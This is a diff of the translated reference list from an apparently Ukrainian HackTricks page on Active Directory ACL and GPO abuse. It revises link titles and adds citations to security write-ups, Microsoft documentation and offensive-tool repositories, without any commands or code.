 - [5] [Підвищення привілеїв за допомогою ACL в Active Directory](https://blog.fox-it.com/2018/04/26/escalating-privileges-with-acls-in-active-directory/)
-- [6] [Сканування привілеїв Active Directory та привілейованих облікових записів](https://adsecurity.org/?p=3658)
+- [6] [Пошук привілеїв і привілейованих облікових записів в Active Directory](https://adsecurity.org/?p=3658)
 - [7] [Конструктор ActiveDirectoryAccessRule — Microsoft Learn](https://learn.microsoft.com/en-us/dotnet/api/system.directoryservices.activedirectoryaccessrule.-ctor?view=netframework-4.7.2#System_DirectoryServices_ActiveDirectoryAccessRule__ctor_System_Security_Principal_IdentityReference_System_DirectoryServices_ActiveDirectoryRights_System_Security_AccessControl_AccessControlType_)
 - [8] [BloodyAD — операції з атрибутами AD/UAC у Linux](https://github.com/CravateRouge/bloodyAD)
-- [9] [Samba — net rpc (членство в групі)](https://www.samba.org/)
-- [10] [HTB Puppy: зловживання ACL AD, злам Argon2 у KeePassXC і розшифрування DPAPI для отримання прав адміністратора DC](https://0xdf.gitlab.io/2025/09/27/htb-puppy.html)
-- [11] [TrustedSec — ARP навколо й дізнайся: перехоплення UNC-шляхів GPO для виконання коду та NTLM relay](https://trustedsec.com/blog/arp-around-and-find-out-hijacking-gpo-unc-paths-for-code-execution-and-ntlm-relay)
-- [12] [GPOddity: експлуатація GPO Active Directory через NTLM relay та інше](https://www.synacktiv.com/publications/gpoddity-exploiting-active-directory-gpos-through-ntlm-relaying-and-more)
-- [13] [OU — смієтеся? — Petros Koutroumpis](https://labs.withsecure.com/publications/ou-having-a-laugh)
-- [14] [OUned.py: експлуатація прихованих векторів атак ACL організаційних підрозділів в Active Directory](https://www.synacktiv.com/publications/ounedpy-exploiting-hidden-organizational-units-acl-attack-vectors-in-active-directory)
+- [9] [Samba — net rpc (членство в групах)](https://www.samba.org/)
+- [10] [HTB Puppy: зловживання ACL в AD, злам Argon2 у KeePassXC і розшифрування DPAPI для отримання прав адміністратора контролера домену](https://0xdf.gitlab.io/2025/09/27/htb-puppy.html)
+- [11] [TrustedSec — ARP навколо та дізнайтеся: перехоплення UNC-шляхів GPO для виконання коду та ретрансляції NTLM](https://trustedsec.com/blog/arp-around-and-find-out-hijacking-gpo-unc-paths-for-code-execution-and-ntlm-relay)
+- [12] [GPOddity: експлуатація GPO Active Directory через ретрансляцію NTLM та інше](https://www.synacktiv.com/publications/gpoddity-exploiting-active-directory-gpos-through-ntlm-relaying-and-more)
+- [13] [OU, посміємося? — Petros Koutroumpis](https://labs.withsecure.com/publications/ou-having-a-laugh)
+- [14] [OUned.py: експлуатація векторів атак ACL прихованих організаційних підрозділів в Active Directory](https://www.synacktiv.com/publications/ounedpy-exploiting-hidden-organizational-units-acl-attack-vectors-in-active-directory)
 - [15] [Імітація легітимних служб Active Directory у мережі: випадок експлуатації GPO](https://synacktiv.com/en/publications/simulating-legitimate-active-directory-services-on-the-network-the-case-of-gpo.html)
 - [16] [Synacktiv GPOddity](https://github.com/synacktiv/GPOddity)
 - [17] [Synacktiv OUned](https://github.com/synacktiv/OUned)
 - [18] [HTB: Hercules — переміщення між OU та зловживання успадкованими ACL](https://0xdf.gitlab.io/2026/09/21/htb-hercules.html)
+- [19] [Фільтр SID як межа безпеки між доменами? (Частина 4) — атака GPO на сайті](https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-4)
+- [20] [Невидимі сайти: перелік і атаки на сайти Active Directory](https://www.synacktiv.com/en/publications/site-unseen-enumerating-and-attacking-active-directory-sites)
+- [21] [New-GPLink — Microsoft Learn](https://learn.microsoft.com/en-us/powershell/module/grouppolicy/new-gplink?view=windowsserver2025-ps)
+- [22] [GroupPolicyBackdoor](https://github.com/synacktiv/GroupPolicyBackdoor)
+- [23] [Get-ADDomainController — Microsoft Learn](https://learn.microsoft.com/en-us/powershell/module/activedirectory/get-addomaincontroller?view=windowsserver2025-ps)
+- [24] [Область дії групової політики у Windows — Microsoft Learn](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/manage/group-policy/group-policy-scope)
+{{#include ../../../banners/hacktricks-training.md}}
